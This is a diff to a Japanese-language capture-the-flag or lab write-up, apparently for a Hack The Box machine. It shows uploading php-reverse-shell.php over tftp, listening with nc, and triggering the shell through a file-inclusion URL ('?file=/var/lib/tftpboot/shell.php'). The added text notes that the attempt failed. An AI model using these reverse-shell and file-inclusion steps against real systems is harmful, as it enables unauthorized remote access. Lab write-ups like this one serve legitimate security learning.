@@ -77,8 +77,23 @@ tftp> put php-reverse-shell.php
 ```
 
 Attacker側でncを使ってリッスンしておいて、下記URLにアクセスして、
-リバースシェルを取ることができる。
-```http://10.129.41.80/uploads/php-reverse-shell.php```
+リバースシェルを取ることができる...はずがエラーとなった。
+```http://10.129.95.185/?file=/var/lib/tftpboot/shell.php```
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
 
 ### 使いやすいシェル
 
